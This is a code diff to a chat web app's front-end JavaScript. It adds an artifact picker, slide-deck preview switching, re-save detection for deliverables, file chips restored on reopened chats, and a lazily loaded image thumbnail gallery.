+    if (picker && ref) _stageArtifact(picker.itemFromRef(ref, _artifactRows));
+    return !!ref;
+  }
+
+  if (artifactSearchEl) {
+    artifactSearchEl.addEventListener("input", () => {
+      _paintArtifactRows();
+      // The loaded page is the newest 50; search text re-asks the server,
+      // which searches every artifact the reader can read. A pasted
+      // reference is not a search.
+      clearTimeout(_artifactSearchTimer);
+      const q = artifactSearchEl.value.trim();
+      if (_pastedArtifactRef(q)) return;
+      _artifactSearchTimer = setTimeout(() => _loadArtifacts(q), 250);
+    });
+    artifactSearchEl.addEventListener("keydown", (e) => {
+      if (e.key === "Enter" && _stagePastedArtifact()) e.preventDefault();
+    });
+  }
+  if (artifactPasteBtn) artifactPasteBtn.addEventListener("click", _stagePastedArtifact);
+
   // ── Wire menu items → dialogs ─────────────────────────────────────────────
 
   if (plusMenu) {
@@ -12669,6 +15725,9 @@ if (_recoveredDraftAttachments.length) {
         } else if (action === "media") {
           resetMediaDialog();
           openOverlay(MEDIA_OVERLAY);
+        } else if (action === "artifact") {
+          openOverlay(ARTIFACT_OVERLAY);
+          _openArtifactPicker();
         } else if (action === "existing") {
           openOverlay(EXISTING_OVERLAY);
           _loadExistingUploads();
@@ -12820,8 +15879,22 @@ if (_recoveredDraftAttachments.length) {
   }
   function openDeckPreview(chatId, f, auto) {
     if (!isDeck(f) || !document.querySelector(DECK_ISLAND)) return false;
+    // Every deck of the chat goes along, so the pane can switch between them
+    // without the reader hunting for the other chip.
+    const decks = _chatDecks.some((d) => d.path === f.path)
+      ? _chatDecks
+      : [..._chatDecks, { path: f.path, name: f.name, version: saveStamp(f) }];
     document.dispatchEvent(new CustomEvent("agnes:deck-preview-open", {
-      detail: { chatId: chatId, path: f.path, name: f.name, auto: !!auto },
+      detail: {
+        chatId: chatId,
+        path: f.path,
+        name: f.name,
+        auto: !!auto,
+        // Which save of the file this is: closing one version of a deck does
+        // not keep the agent's next save of it from opening by itself.
+        version: saveStamp(f),
+        decks: decks,
+      },
     }));
     return true;
   }
@@ -13137,6 +16210,7 @@ if (_recoveredDraftAttachments.length) {
     updateFilesBadge(files.length);
     _filesSessionId = chatId;
     _knownOutputs = knownFrom(files);
+    _chatDecks = decksFrom(files);
     _baselineKnown = true;
   }
 
@@ -13222,11 +16296,42 @@ if (_recoveredDraftAttachments.length) {
     return typeof f.path === "string" && f.path.startsWith(OUTPUTS_PREFIX);
   }
 
-  // The deliverables seen so far, each path mapped to its `modified_at`. A
-  // deck the agent saves again keeps its path, and only the stamp moving says
-  // its slides changed.
+  // The deliverables seen so far, each path mapped to what says which save it
+  // is. A deck the agent saves again keeps its path, and only these moving
+  // say its slides changed.
   function knownFrom(files) {
-    return new Map(files.filter(isDeliverable).map((f) => [f.path, f.modified_at]));
+    return new Map(
+      files.filter(isDeliverable).map((f) => [f.path, { mtime: f.modified_at || null, size: f.size_bytes }]),
+    );
+  }
+
+  // Saved again since `known`? The host listing carries `modified_at`; the
+  // engine's live listing carries none (its harvested fallback does), so a
+  // stamp is compared only when both sides have one — a listing switching
+  // source is not a new save — and the size, which every listing carries,
+  // catches the rest. Without it a re-saved deck on an engine instance never
+  // looked rewritten and never came back on screen.
+  function savedAgain(known, f) {
+    if (known.mtime && f.modified_at && known.mtime !== f.modified_at) return true;
+    return typeof known.size === "number" && typeof f.size_bytes === "number" && known.size !== f.size_bytes;
+  }
+
+  // Which save of a deck, for "the user closed this one": the size plus the
+  // stamp where the listing has one, so a same-size rewrite on a host-backed
+  // instance is a new version too. A listing switching source changes this
+  // key, but it never matters there: the pane is only asked to open itself
+  // after `savedAgain` saw a real new save.
+  function saveStamp(f) {
+    if (typeof f.size_bytes !== "number") return f.modified_at || undefined;
+    return "size:" + f.size_bytes + (f.modified_at ? "@" + f.modified_at : "");
+  }
+
+  // The chat's decks, in listing order, for the pane's deck switcher.
+  let _chatDecks = [];
+  function decksFrom(files) {
+    return files
+      .filter(isDeck)
+      .map((f) => ({ path: f.path, name: f.name, version: saveStamp(f) }));
   }
 
   // The baseline is established when the conversation OPENS. Deriving it
@@ -13255,18 +16360,41 @@ if (_recoveredDraftAttachments.length) {
     const seq = ++_filesSeq;
     _filesSessionId = chatId;
     _knownOutputs = new Map();
+    _chatDecks = [];
     _baselineKnown = false;
     updateFilesBadge(0);
     if (drawerOpen() && filesListEl) {
       filesListEl.replaceChildren();
       setFilesStatus("Loading…");
     }
-    const { files, truncated, supported, ok } = await fetchSessionFiles(chatId, { quiet: true });
+    // The history pass reuses this listing only while it is in flight: once
+    // settled it is a snapshot, and a later redraw (a reconnect) must see the
+    // files written since.
+    const listing = fetchSessionFiles(chatId, { quiet: true });
+    const entry = { chatId, listing };
+    _openListing = entry;
+    const { files, truncated, supported, ok } = await listing;
+    if (_openListing === entry) _openListing = null;
     // A newer switch (or a turn-end baseline) landed while this was in
     // flight — that one owns the state now.
     if (!ok || seq !== _filesSeq || currentChatId !== chatId) return;
     _knownOutputs = knownFrom(files);
+    _chatDecks = decksFrom(files);
     _baselineKnown = true;
+    updateFilesBadge(files.length);
+    if (drawerOpen()) renderFileList(chatId, files, truncated, supported);
+  });
+
+  let _uploadListSeq = 0;
+  let _uploadListApplied = 0;
+  document.addEventListener("agnes:upload-complete", async () => {
+    const chatId = currentChatId;
+    if (!chatId) return;
+    const mine = ++_uploadListSeq;
+    const owner = _filesSeq;
+    const { files, truncated, supported, ok } = await fetchSessionFiles(chatId, { quiet: true });
+    if (!ok || mine < _uploadListApplied || owner !== _filesSeq || currentChatId !== chatId) return;
+    _uploadListApplied = mine;
     updateFilesBadge(files.length);
     if (drawerOpen()) renderFileList(chatId, files, truncated, supported);
   });
@@ -13290,6 +16418,7 @@ if (_recoveredDraftAttachments.length) {
       if (!seed.ok || seq !== _filesSeq || currentChatId !== chatId) return;
       _filesSessionId = chatId;
       _knownOutputs = knownFrom(seed.files);
+      _chatDecks = decksFrom(seed.files);
       _baselineKnown = true;
       updateFilesBadge(seed.files.length);
       return;
@@ -13307,9 +16436,13 @@ if (_recoveredDraftAttachments.length) {
     // on the answer that first made it), but its slides changed, so it is
     // shown again.
     const rewritten = deliverables.filter(
-      (f) => isDeck(f) && _knownOutputs.has(f.path) && _knownOutputs.get(f.path) !== f.modified_at,
+      (f) => (isDeck(f) || isGalleryImage(f)) && _knownOutputs.has(f.path) && savedAgain(_knownOutputs.get(f.path), f),
     );
     _knownOutputs = knownFrom(files);
+    _chatDecks = decksFrom(files);
+    // An open pane's deck switcher learns about decks this turn wrote, even
+    // when the pane does not move to one of them.
+    document.dispatchEvent(new CustomEvent("agnes:deck-list", { detail: { chatId, decks: _chatDecks } }));
     if (drawerOpen()) renderFileList(chatId, files, truncated, supported);
     if (!fresh.length && !rewritten.length) return;
     // The file belongs to the turn that made it, so it is delivered THERE —
@@ -13317,10 +16450,12 @@ if (_recoveredDraftAttachments.length) {
     // throwing a panel over the conversation. The drawer stays reachable from
     // the header for everything the session has accumulated; it just stops
     // being the thing that interrupts the read.
-    renderFileChips(chatId, fresh);
+    // A deck saved again gets a chip on the answer that saved it too: that
+    // answer says so, and the reader should not have to scroll back for it.
+    renderFileChips(chatId, [...fresh, ...rewritten]);
     // A deck the turn just wrote is shown, not only mentioned — unless the
     // user closed the pane in this chat (the island ignores `auto` then).
-    const newestDeck = [...rewritten, ...fresh.filter(isDeck)].pop();
+    const newestDeck = [...rewritten.filter(isDeck), ...fresh.filter(isDeck)].pop();
     if (newestDeck) openDeckPreview(chatId, newestDeck, true);
   });
 
@@ -13332,7 +16467,261 @@ if (_recoveredDraftAttachments.length) {
     const bubble = articles.length
       ? articles[articles.length - 1].querySelector(".msg-bubble")
       : null;
-    if (!bubble || !files.length) return;
+    attachFileChips(bubble, chatId, files);
+  }
+
+  // ── chips on a reopened conversation ──────────────────────────────────────
+  // A chip is added live, at the end of the turn that wrote the file, and the
+  // transcript does not persist it — so a reopened chat showed no way back to
+  // its files but the drawer, under an answer still saying "the preview is
+  // open on the right". Nothing records which turn wrote which file (the
+  // engine listing has no mtime), but the answer that delivers a file names
+  // it, so each deliverable goes back on every answer that names it.
+  // One named nowhere gets no chip; the drawer still lists it.
+  let _openListing = null;
+
+  function restoreFileChips(chatId, files) {
+    const bubbles = [...document.querySelectorAll("#chat-messages .msg-assistant .msg-bubble")];
+    if (!bubbles.length) return;
+    const texts = bubbles.map((b) => b.textContent || "");
+    const byBubble = new Map();
+    for (const f of files.filter(isDeliverable)) {
+      // The whole name, not a substring: `deck.pptx` must not land on an
+      // answer about `old-deck.pptx`. Every answer that names it gets the
+      // chip, as live delivery gives one to the first answer and to each that
+      // saved the deck again.
+      const named = mentionPattern(f.name);
+      texts.forEach((t, i) => {
+        if (!t.includes(f.path) && !named.test(t)) return;
+        if (!byBubble.has(i)) byBubble.set(i, []);
+        byBubble.get(i).push(f);
+      });
+    }
+    for (const [i, list] of byBubble) attachFileChips(bubbles[i], chatId, list);
+  }
+
+  function mentionPattern(name) {
+    const escaped = name.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
+    return new RegExp("(^|[^\\w.-])" + escaped + "(?![\\w-])");
+  }
+
+  document.addEventListener("agnes:history-rendered", async (e) => {
+    const chatId = (e.detail || {}).chatId;
+    if (!chatId) return;
+    const pending = _openListing && _openListing.chatId === chatId ? _openListing.listing : null;
+    const { files, ok } = await (pending || fetchSessionFiles(chatId, { quiet: true }));
+    if (!ok || currentChatId !== chatId) return;
+    restoreFileChips(chatId, files);
+  });
+
+  // ── the chip of the deck on screen ────────────────────────────────────────
+  let _previewing = null;
+  function markPreviewingChip() {
+    for (const chip of document.querySelectorAll("#chat-messages .cloud-chat-file-chip")) {
+      const on = !!_previewing && _previewing.chatId === currentChatId && chip.dataset.path === _previewing.path;
+      chip.classList.toggle("is-previewing", on);
+      const open = chip.querySelector(".cloud-chat-file-chip-open");
+      if (open) {
+        if (on) open.setAttribute("aria-current", "true");
+        else open.removeAttribute("aria-current");
+      }
+    }
+  }
+  document.addEventListener("agnes:deck-preview-shown", (e) => {
+    _previewing = e.detail || null;
+    _syncDeckPaneTrack(!!_previewing);
+    markPreviewingChip();
+  });
+
+  const HELPER_SCRIPT_RE = /\.(py|sh|bash|js|mjs|ts|rb|pl|ps1|bat)$/i;
+
+  function withoutHelperScripts(files) {
+    const deliverables = files.filter(f => !HELPER_SCRIPT_RE.test(f.name || f.path || ""));
+    return deliverables.length ? deliverables : files;
+  }
+
+  const GALLERY_IMAGE_EXT = /\.(png|jpe?g|webp|gif)$/i;
+  const GALLERY_MAX_TILES = 12;
+  const GALLERY_MAX_LOADS = 4;
+
+  function isGalleryImage(f) {
+    return isDeliverable(f) && GALLERY_IMAGE_EXT.test(f.name || f.path || "");
+  }
+
+  function galleryThumbUrl(chatId, path) {
+    return (
+      "/api/chat/sessions/" + encodeURIComponent(chatId) +
+      "/files/thumb?path=" + encodeURIComponent(path)
+    );
+  }
+
+  function createLoadQueue(limit) {
+    let active = 0;
+    const waiting = [];
+    function pump() {
+      while (active < limit && waiting.length) {
+        active += 1;
+        const start = waiting.shift();
+        let released = false;
+        start(() => {
+          if (released) return;
+          released = true;
+          active -= 1;
+          pump();
+        });
+      }
+    }
+    return {
+      enqueue(start) {
+        waiting.push(start);
+        pump();
+      },
+    };
+  }
+
+  const _galleryQueue = createLoadQueue(GALLERY_MAX_LOADS);
+  const _galleryOverflow = new WeakMap();
+  const _galleryObserver =
+    typeof IntersectionObserver === "function"
+      ? new IntersectionObserver((entries) => {
+          for (const entry of entries) {
+            if (!entry.isIntersecting) continue;
+            _galleryObserver.unobserve(entry.target);
+            if (entry.target._loadThumb) entry.target._loadThumb();
+          }
+        }, { rootMargin: "200px" })
+      : null;
+
+  function buildGalleryTile(chatId, f) {
+    const tile = document.createElement("button");
+    tile.type = "button";
+    tile.className = "cloud-chat-gallery-tile is-loading";
+    tile.dataset.path = f.path;
+    tile.setAttribute("aria-label", f.name);
+
+    const img = document.createElement("img");
+    img.className = "cloud-chat-gallery-img";
+    img.decoding = "async";
+    img.alt = f.name;
+
+    const note = document.createElement("span");
+    note.className = "cloud-chat-gallery-note";
+
+    let state = "loading";
+
+    function setState(next, text) {
+      state = next;
+      tile.classList.remove("is-loading", "is-failed", "is-animated");
+      if (next !== "ok") tile.classList.add("is-" + next);
+      note.textContent = text || "";
+    }
+
+    function showFailure(status, detail) {
+      if (status === 415 && detail === "animated") setState("animated", "Animated \u2014 open");
+      else setState("failed", "Preview unavailable \u2014 retry");
+    }
+
+    function load() {
+      setState("loading", "");
+      _galleryQueue.enqueue((done) => {
+        if (!tile.isConnected) {
+          setState("failed", "Preview unavailable \u2014 retry");
+          done();
+          return;
+        }
+        fetch(galleryThumbUrl(chatId, f.path), { credentials: "same-origin" })
+          .then((r) => {
+            if (!r.ok) {
+              return r
+                .json()
+                .catch(() => ({}))
+                .then((b) => showFailure(r.status, b && b.detail));
+            }
+            return r.blob().then(
+              (blob) =>
+                new Promise((resolve) => {
+                  const url = URL.createObjectURL(blob);
+                  img.onload = () => {
+                    URL.revokeObjectURL(url);
+                    setState("ok", "");
+                    resolve();
+                  };
+                  img.onerror = () => {
+                    URL.revokeObjectURL(url);
+                    img.removeAttribute("src");
+                    showFailure(0);
+                    resolve();
+                  };
+                  img.src = url;
+                }),
+            );
+          })
+          .catch(() => showFailure(0))
+          .finally(done);
+      });
+    }
+
+    tile.addEventListener("click", () => {
+      if (state === "failed") load();
+      else if (state !== "loading") openPreview(chatId, f);
+    });
+
+    tile._loadThumb = load;
+    tile.appendChild(img);
+    tile.appendChild(note);
+    if (_galleryObserver) _galleryObserver.observe(tile);
+    else setTimeout(load, 0);
+    return tile;
+  }
+
+  function placeGalleryTile(gallery, tile) {
+    const more = gallery.querySelector(":scope > .cloud-chat-gallery-more");
+    if (more) gallery.insertBefore(tile, more);
+    else gallery.appendChild(tile);
+  }
+
+  function refreshGalleryMore(gallery, chatId) {
+    const existing = gallery.querySelector(":scope > .cloud-chat-gallery-more");
+    if (existing) existing.remove();
+    const rest = _galleryOverflow.get(gallery) || [];
+    if (!rest.length) return;
+    const more = document.createElement("button");
+    more.type = "button";
+    more.className = "cloud-chat-gallery-more";
+    more.textContent = "+" + rest.length + " more";
+    more.addEventListener("click", () => {
+      const pending = _galleryOverflow.get(gallery) || [];
+      _galleryOverflow.set(gallery, []);
+      more.remove();
+      for (const f of pending) placeGalleryTile(gallery, buildGalleryTile(chatId, f));
+    });
+    gallery.appendChild(more);
+  }
+
+  function attachGallery(bubble, chipsRow, chatId, files) {
+    const images = files.filter(isGalleryImage);
+    if (!images.length) return;
+    let gallery = bubble.querySelector(":scope > .cloud-chat-gallery");
+    if (!gallery) {
+      gallery = document.createElement("div");
+      gallery.className = "cloud-chat-gallery";
+      bubble.insertBefore(gallery, chipsRow);
+      _galleryOverflow.set(gallery, []);
+    }
+    const overflow = _galleryOverflow.get(gallery);
+    for (const f of images) {
+      if (gallery.querySelector(`[data-path="${CSS.escape(f.path)}"]`)) continue;
+      if (overflow.some((o) => o.path === f.path)) continue;
+      const shown = gallery.querySelectorAll(":scope > .cloud-chat-gallery-tile").length;
+      if (shown < GALLERY_MAX_TILES && !overflow.length) placeGalleryTile(gallery, buildGalleryTile(chatId, f));
+      else overflow.push(f);
+    }
+    refreshGalleryMore(gallery, chatId);
+  }
+
+  function attachFileChips(bubble, chatId, allFiles) {
+    if (!bubble || !allFiles.length) return;
+    const files = withoutHelperScripts(allFiles);
 
     let row = bubble.querySelector(":scope > .cloud-chat-file-chips");
     if (!row) {
@@ -13349,18 +16738,31 @@ if (_recoveredDraftAttachments.length) {
       if (row.querySelector(`[data-path="${CSS.escape(f.path)}"]`)) continue;
       row.appendChild(buildFileChip(chatId, f));
     }
+    attachGallery(bubble, row, chatId, files);
+    markPreviewingChip();
   }
+
+  if (typeof window !== "undefined") window.__agnesAttachFileChipsToBubble = attachFileChips;
 
   function buildFileChip(chatId, f) {
     const chip = document.createElement("div");
     chip.className = "cloud-chat-file-chip";
     chip.dataset.path = f.path;
 
-    const label = document.createElement("span");
+    // A deck's name is its main action: clicking it opens the slides, the way
+    // a name opens the file everywhere else. Other files keep a plain label.
+    const label = document.createElement(isDeck(f) ? "button" : "span");
     label.className = "cloud-chat-file-chip-label";
     // textContent — an agent chose this filename.
     label.textContent = f.name;
-    label.title = f.path;
+    if (!isDeck(f)) label.title = f.path;
+    if (isDeck(f)) {
+      label.type = "button";
+      label.classList.add("cloud-chat-file-chip-open");
+      // The shared fast tooltip (js/components/tooltip.js), not the native one.
+      label.dataset.tip = "Preview " + f.name;
+      label.addEventListener("click", () => openPreview(chatId, f));
+    }
 
     const size = document.createElement("span");
     size.className = "cloud-chat-file-chip-size";
@@ -13450,6 +16852,7 @@ if (_recoveredDraftAttachments.length) {
   // the restore awaits it (an empty session's greeting is read from it) rather
   // than the resolved placeholder.
   initAgentSelect();
+  _syncMemoryControl();
   // #1973: a `?session=` deep link (which is also what a refresh of an open
   // conversation is) starts restoring HERE — before the sidebar fetch, before
   // the dashboard wiring — so the pre-conversation hero never shows for a
@@ -13490,6 +16893,10 @@ if (_recoveredDraftAttachments.length) {
     // Dashboard empty state — the Agnes input is the page's main affordance.
     _composer.focus();
   }
+  // The composer is usable from here: its handlers were wired as the module
+  // evaluated, and this is the last synchronous step of the bootstrap before
+  // it waits on the sidebar, which the composer does not need.
+  _journeyEndAfterPaint("chat_load");
   // Sidebar list — a failed fetch must not break the page: the history list
   // shows its FAILED state (never the empty one — TCRD-207/DES-153), the
   // dashboard renders its suggestions without the personalized resume row
@@ -13536,27 +16943,43 @@ if (_recoveredDraftAttachments.length) {
   // conversation.
   const _agentSlug = _takeAgentSlugFromUrl();
   const _artifactId = _takeArtifactIdFromUrl();
+  // `&comment=<thread id>` — "Incorporate into a new version" on an open
+  // comment: the same session, a different pre-filled (never sent) request.
+  const _foldCommentId = _takeFoldCommentIdFromUrl();
+  const _artifactAsk = _takeArtifactAskFromUrl();
+  const _artifactVersion = _artifactId ? _takeArtifactVersionFromUrl() : null;
   if ((_agentSlug || _artifactId) && !currentChatId && !_hadInitialSession) {
-    hideCapabilities();
-    newChat(_artifactId ? null : _agentSlug || null, _artifactId || null)
-      // The conversation is open and its "Discussing" line drawn (from the
-      // created row); offer the first question without sending it.
-      .then(() => { if (_artifactId && currentChatId) _prefillArtifactStarter(); })
-      .catch((err) => {
-        console.error("chat: could not start a session for this deep link", err);
-        if (!handleExpiredSession(err) && window.appToast) {
-          const msg = _artifactId ? _artifactStartMessage(err) : _agentStartMessage(err);
-          window.appToast({ kind: requestErrorTone(err.status, err.code || err.message), msg });
-        }
-        // Put the page back. The dashboard was hidden one line up in anticipation
-        // of a conversation that never opened, and nothing else was going to
-        // restore it — so a stale link (a renamed or deleted agent, which answers
-        // 404, or the concurrency cap, which answers 429) left a BLANK chat page
-        // behind a toast that fades. Same posture as submitUserMessage's own
-        // failure path: nothing started, so hand back the state we came from.
-        showCapabilities();
-        _syncAgentIdentity();
-      });
+    if (_artifactId && _artifactAsk) {
+      hideCapabilities();
+      const _composerGenAtStart = _composerInputGen;
+      _adoptOrCreateBoundArtifactChat(_artifactId, { fresh: !!_foldCommentId, version: _artifactVersion })
+        .then(({ sessionId, created }) => {
+          if (created && sessionId) _prefillArtifactStarter(_artifactId, _foldCommentId, sessionId, _composerGenAtStart);
+        })
+        .catch((err) => {
+          console.error("chat: could not open the conversation for this artifact", err);
+          if (!handleExpiredSession(err) && window.appToast) {
+            window.appToast({ kind: requestErrorTone(err.status, err.code || err.message), msg: _artifactStartMessage(err) });
+          }
+          showCapabilities();
+          _syncAgentIdentity();
+        });
+    } else {
+      hideCapabilities();
+      const _composerGenAtStart = _composerInputGen;
+      _pendingMemoryOff = false;
+      newChat(_artifactId ? null : _agentSlug || null, _artifactId || null)
+        .then((sessionId) => { if (_artifactId && sessionId) _prefillArtifactStarter(_artifactId, _foldCommentId, sessionId, _composerGenAtStart); })
+        .catch((err) => {
+          console.error("chat: could not start a session for this deep link", err);
+          if (!handleExpiredSession(err) && window.appToast) {
+            const msg = _artifactId ? _artifactStartMessage(err) : _agentStartMessage(err);
+            window.appToast({ kind: requestErrorTone(err.status, err.code || err.message), msg });
+          }
+          showCapabilities();
+          _syncAgentIdentity();
+        });
+    }
   }
   // Chat-driven onboarding — render the journey panel and prime the greeting/
   // gap-resolver hooks. Best-effort: a failure here never blocks the chat.
@@ -13569,7 +16992,7 @@ if (_recoveredDraftAttachments.length) {
     // The first pass drew the bubble and stopped at the takeover: the card
     // sends for real now, with ITS bubble as the echo (one bubble, one
     // tracker entry — and the one a failure marks not sent).
-    resubmit: (text, el) => submitUserMessage(text, { echo: false, el: el || null }),
+    resubmit: (text, el, artifacts, selection) => submitUserMessage(text, { echo: false, el: el || null, submitId: _submitIdCarrying(artifacts, selection) }),
     scrollToBottom: () => maybeScrollToBottom(),
     // Unconditionally bring the newest message into view — used as a fallback
     // when maybeScrollToBottom() no-ops (user scrolled up, or the thread was
@@ -13595,5 +17018,17 @@ if (window.__AGNES_STREAM_BENCH__ === true) {
     currentBody: () => currentAssistantBody,
     renderAnswerMarkdown,
     enhanceTables,
+    // web/gates/chat-journeys.spec.ts drives the journey metrics directly:
+    // what reaches the wire for an ended, a cancelled and a hidden journey.
+    journeys: Object.freeze({
+      start: _journeyStart,
+      end: _journeyEnd,
+      cancel: _journeyCancel,
+      tag: _journeyTag,
+      retag: _journeyRetag,
+      drop: _journeyDrop,
+      pending: () => [..._journeys.keys()],
+      flush: _journeyFlush,
+    }),
   });
 }
